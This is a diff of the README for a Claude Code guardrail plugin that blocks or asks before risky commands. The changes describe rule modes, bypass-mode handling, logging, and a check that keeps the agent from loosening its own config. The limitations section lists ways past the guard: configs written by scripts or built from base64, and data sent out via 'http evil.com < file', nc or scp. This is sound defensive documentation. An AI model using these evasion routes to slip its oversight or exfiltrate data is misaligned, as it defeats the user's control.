@@ -36,13 +36,27 @@ nine-lives [force-push]: force push can overwrite other people's commits and
 cannot be undone on the remote.
 Instead: Push normally. If the remote moved, `git pull --rebase` on your branch
 first. For your own branch only, ask the user to approve `--force-with-lease`.
-To change this: {"rules":{"force-push":"off"}} in .claude/nine-lives.json, or
-{"allowCommands":["git push --force origin main"]} to allow just this command.
+To change this: {"allowCommands":["git push --force origin main"]} allows just
+this command; {"rules":{"force-push":"warn"}} in .claude/nine-lives.json only
+warns ("off" stops it).
 
 > Claude: Force push is blocked. I'll create a branch, push that, and open a pull request.
 ```
 
 The call never ran. Claude got the reason and the safe alternative in the same message, so it fixes its own plan instead of asking you.
+
+## How to turn a rule off
+
+Every deny and every prompt ends with the exact line that changes it. Put it in `.claude/nine-lives.json` (this project) or `~/.claude/nine-lives.json` (all projects):
+
+```json
+{ "rules": { "merge-gate": "warn" } }
+```
+
+`"warn"` lets the command run and only tells Claude why it is risky; `"off"` stops the rule. `/nine-lives` lists every rule with its mode, `/nine-lives stats` names the rules that asked more than 5 times on one day. Two lines are read only from `~/.claude/nine-lives.json`, so a repo you clone cannot loosen them:
+
+- The config-edit check: `{"rules":{"config-edit":"warn"}}` (`ask`, `warn` or `deny`).
+- What an `ask` becomes in bypass mode: `{"bypass":{"infra-delete":"warn"}}` (see [Bypass mode](#bypass-mode-no-prompts)).
 
 ## How it works
 
@@ -151,6 +165,7 @@ A project file can loosen or tighten. It is checked into the repo, so everyone o
 {
   "preset": "balanced",
   "rules": { "add-all": "off", "push-main": "block" },
+  "bypass": { "infra-delete": "warn" },
   "protectedBranches": ["main", "master", "release"],
   "allowCommands": ["git push --force-with-lease origin feat/*"],
   "secretFiles": ["*.vault", "ops/keys/**"],
@@ -163,8 +178,9 @@ A project file can loosen or tighten. It is checked into the repo, so everyone o
 }
 ```
 
-- `rules`: rule id to `off`, `warn`, `ask` or `block`. One extra id, `config-edit`, takes `ask` (default), `warn` or `deny` and is read only from `~/.claude/nine-lives.json`: `{"rules":{"config-edit":"warn"}}`. A project file, a preset and `"off": ["all"]` do not change it.
-- `off`: shortcut list, the same as setting each id to `off`. `"all"` switches every rule off.
+- `rules`: rule id to `off`, `warn`, `ask` or `block`. One extra id, `config-edit`, takes `ask` (default), `warn` or `deny` and is read only from `~/.claude/nine-lives.json`: `{"rules":{"config-edit":"warn"}}`. A project file, a preset and `"off": ["all"]` do not change it. An unknown rule id is ignored with a warning that lists the valid ids.
+- `bypass`: what an `ask` becomes in bypassPermissions / dontAsk mode, per rule: `warn`, `deny` or `ask` (keep the prompt). Read only from `~/.claude/nine-lives.json`. See [Bypass mode](#bypass-mode-no-prompts).
+- `off`: shortcut list, the same as setting each id to `off`. `"all"` switches every rule off. `config-edit` cannot be in this list.
 - `allowCommands`: commands that always pass. Each entry is a string or `{"pattern": "...", "note": "..."}`. The pattern is a glob, where `*` matches one word (no spaces, no shell operators) and `**` matches anything, or a regex written as `/.../` (it must match the whole command). Each command in a chain is matched on its own, so `npm test && git push -f origin feat/x` passes the push part and the rest is judged separately. `git push --force origin feat/*` allows `feat/x` but not `feat/x main`.
 - `secretFiles`: extra file patterns that count as secrets. No slash in the pattern means the file name anywhere; a slash anchors it at the project root (use `**/` for any depth). Absolute paths and `./x/../y` are normalised first.
 - `ignorePaths`: files the commit-time secret scan skips. Same pattern rules. From a project file it skips the content scan only; secret-type file names (`.env`, `*.pem`) are still caught.
@@ -176,16 +192,26 @@ A project file can loosen or tighten. It is checked into the repo, so everyone o
 
 ### Unattended runs
 
-In a run where nobody watches (a cron job, `claude -p`, a background agent), an `ask` waits for an answer that never comes or wastes a retry. In unattended mode every `ask` becomes a `deny`, and the reason ends with: "Unattended run: no one can approve this. Do the safe alternative or report it as blocked." `block` and `warn` do not change. The config-edit prompt becomes a deny too, so an unattended Claude can never loosen its own guard (unless your user file sets `config-edit` to `warn`).
+In a run where nobody watches (a cron job, `claude -p`, a background agent), an `ask` waits for an answer that never comes or wastes a retry. In unattended mode every `ask` that is still left becomes a `deny`, and the reason starts with: "Unattended run: no one can approve this. Do the safe alternative or report it as blocked." `block` and `warn` do not change. The config-edit prompt becomes a deny too, so an unattended Claude can never loosen its own guard (unless your user file sets `config-edit` to `warn`).
 
 - `"unattended": true` or `NINE_LIVES_UNATTENDED=1`: always on. `false` or `NINE_LIVES_UNATTENDED=0`: always off.
 - `"auto"` (default): on only when Claude Code runs with `--permission-mode dontAsk`. `claude -p` reports the same mode as an interactive session, so it cannot be told apart: set `NINE_LIVES_UNATTENDED=1` in the script that starts it.
+
+### Bypass mode (no prompts)
+
+Who runs Claude Code with `--dangerously-skip-permissions` (bypassPermissions) or `--permission-mode dontAsk` does not expect prompts. In these two modes nine-lives never asks. Each `ask` becomes:
+
+- `warn` for config-edit and for the workflow rules: force-lease, push-main, commit-main, no-verify, add-all, config-alias, merge-gate, pkill-pattern, delete-outside, outbound.
+- `deny` for the rest: they lose data, publish code or hide a command (repo-visibility, data-delete, infra-delete, obfuscated, and the destructive git rules that only ask in the relaxed preset). The always-on rules (rm-rf, secrets, disk-wipe and the others a project file cannot switch off) are always denied.
+- `deny` for every rule with the strict preset.
+
+`block`, `warn` and `off` do not change. A deny says it happened because of bypass mode and ends with the line that turns it into a warning. Change one rule in `~/.claude/nine-lives.json`: `{"bypass":{"infra-delete":"warn","merge-gate":"deny"}}`; `"ask"` keeps the prompt (in dontAsk it is still denied, as in unattended runs). `/nine-lives` shows the result in its `bypass` column. A project file cannot set `bypass`.
 
 ### Block log and stats
 
 Every deny, ask and warning adds one JSON line to `~/.claude/nine-lives.log`: time, rule id, decision, tool, the name of the working folder, and the first 80 characters of the command. Key formats and the values after `password=`, `token:`, `auth...:`, `session=`, `cookie:` and similar names are replaced with `[redacted]` (this can also hide harmless text such as `author: x`), and secret-type paths with `[secret-path]`; for Read and Grep only the file name is logged. The log moves to `nine-lives.log.1` at about 1 MB. A log that cannot be written is skipped; it never blocks a call. `"log": false` switches it off.
 
-`/nine-lives stats` (or `node hooks/guard.js stats [days]`) counts the lines per rule and decision, last 7 days by default. Use it to see which rules fire most and which ones to tune.
+`/nine-lives stats` (or `node hooks/guard.js stats [days]`) counts the lines per rule and decision, last 7 days by default. Use it to see which rules fire most and which ones to tune. A rule that asked more than 5 times on one day is listed under "Noisy rules" with the line that turns it into a warning.
 
 ### Sessions started before an install
 
@@ -285,7 +311,7 @@ sequenceDiagram
 
 - Claude offers the narrowest option first: this exact command in `allowCommands`, then the rule to `warn`, then the rule `off`. Project scope is the default; your user file only if you say "everywhere".
 - Every entry can carry a note: `{"pattern": "git push --force-with-lease origin feat/*", "note": "user allowed on 2026-12-10: force-push own feature branches"}`. A plain string still works.
-- **Claude cannot loosen its own guard.** An Edit or Write of a nine-lives config file, and a Bash command that can write one or a Claude `settings*.json`, `hooks/` or `plugins/` inside a `.claude` folder, gets a permission prompt. It covers `echo >`, `sed -i`, `cp`, `mv`, `tee`, `rm`, `node -e`, `python -c` and similar. Reading them, and writing other files in a command that mentions them, is fine. You see the exact change before it happens. Only your user file can change this: `{"rules":{"config-edit":"warn"}}` turns the prompt into a note, `"deny"` blocks it.
+- **Claude cannot loosen its own guard.** An Edit or Write of a nine-lives config file, and a Bash command that can write one or a Claude `settings*.json`, `hooks/` or `plugins/` inside a `.claude` folder, gets a permission prompt. It covers `echo >`, `sed -i`, `cp`, `mv`, `tee`, `rm`, `node -e`, `python -c` and similar. Reading them, and writing other files in a command that mentions them, is fine. You see the exact change before it happens. Only your user file can change this: `{"rules":{"config-edit":"warn"}}` turns the prompt into a note, `"deny"` blocks it. In bypass mode the prompt is a note by default (see [Bypass mode](#bypass-mode-no-prompts)).
 - `/nine-lives` lists the remembered allowances with their notes. `/nine-lives forget <rule or exact pattern>` puts the default back (`--user` for the user file). Quote a pattern with `*` in it.
 
 ### A broken config
@@ -347,7 +373,7 @@ This is a set of guardrails, not a security audit. It catches the usual mistakes
 - The database, cloud and container rules read the command line only: SQL in a file (`psql -f drop.sql`), piped in (`echo "DROP TABLE t" | psql`) or in a heredoc, an API call or a script that deletes is not seen. `find . -delete` from the project root is allowed, even with no filter (it would delete `.git` too). `obfuscated` skips a saved copy (`x=$IFS`), so a later `${x}` is not seen. A quoted value after `-m`/`--message`/`--title`/`--body` is not checked on any command, so one passed on to `eval` is not seen either. Deleting a remote branch (`git push --delete feature`) is allowed on purpose: it is routine after a merge.
 - `outbound` reads hosts from the command's target words. A URL in a variable or file counts as unknown and warns, except in `python -c` / `node -e` code that also names an allowed URL literally. A proxy (`-x`, `--proxy`) counts as a target. Data piped into httpie (`http evil.com < file`), data sent by a script file (`python upload.py`), `nc`, `scp` or `gh` is not checked.
 - `allowCommands` trusts what you write. A broad pattern is a broad hole.
-- Config edits ask by default, but the check reads command text. A script that writes the config (`bash fix.sh`), a path built in a way the text does not show, or a tool outside Edit, Write and Bash can still change it. The six protected rules hold against an edit of the project file. Review changes to `.claude/nine-lives.json` in pull requests.
+- Config edits ask by default (a note in bypass mode), but the check reads command text. A script that writes the config (`bash fix.sh`), a path built in a way the text does not show, or a tool outside Edit, Write and Bash can still change it. The six protected rules hold against an edit of the project file. Review changes to `.claude/nine-lives.json` in pull requests.
 - If you run Claude Code with permission prompts switched off, the prompt for a config edit may not appear.
 - How the config-edit check reads a command: it fires when the text could name a config target: `lives` and `json` anywhere (a name like `nine-lives.log` or `nine-lives-notes.md` does not count), a `.claude` folder itself, its `settings*.json`, `hooks/` or `plugins/`, a `.claude` path the text does not fully show (`$x`, `*`, `..`), or an unquoted glob that matches a config name (`*`, `n*`, `nine-lives.js?n`), in any folder, since that folder can be a symlink made earlier in the same command. A quoted glob (`grep ".*"`, JSON `[1]`) is plain text only while no command in the line can run code (`grep`, `sed` without `e`, `cp`, `echo`, `gh` and similar). Once one can (`sh`, `env`, `sudo`, `awk`, `python`, `curl`, `crontab -`, any unknown program), every quoted word that can reach stdout counts, and so does every heredoc body. Quoted words in `x=value` and `for` lists always count. `count(*)` is left out. Then only commands that cannot write a config target pass: `cat`, `ls`, `grep`, `echo`, `cd`, `cut` and similar, `find` without `-exec`, `-delete` or `-fprint`, `git diff/log/show/status/blame`, `git branch --show-current`, `git add` (only when a `.claude` path is all the text names), `gh pr|issue view/list/checks/status/diff/comment/create/edit/close/reopen` and `gh repo view`, and `x=value` alone. A `>` redirect, heredoc (`cat > file <<'EOF'`) and several lines are fine when every redirect is a plain path that is not a config target, from every folder a `cd` in the command reached. `$x` and `$(...)` are fine as arguments of `cat`, `ls`, `grep`, `echo`, `head`, `tail`, `cut` and similar when each `$(...)` is itself plain. Never plain: `$'..'`, braces, a `VAR=x` prefix or a variable that changes other programs (`GIT_*`, `PAGER`, `PATH`...), `git -c`, `--web`, `--editor`, a heredoc without quotes whose body runs `$(...)`, a `#` comment inside `` `...` `` or `$(...)`, and anything that is not plain ASCII. Anything else that names the plugin's own repo and says "json" still asks, for example `git add package.json` run inside a folder called `nine-lives`. See issue #7.
 - The guard is not a sandbox. A config file name built from character codes or decoded data (`chr()`, base64) is not seen. For untrusted code, use a container or a sandboxed user.
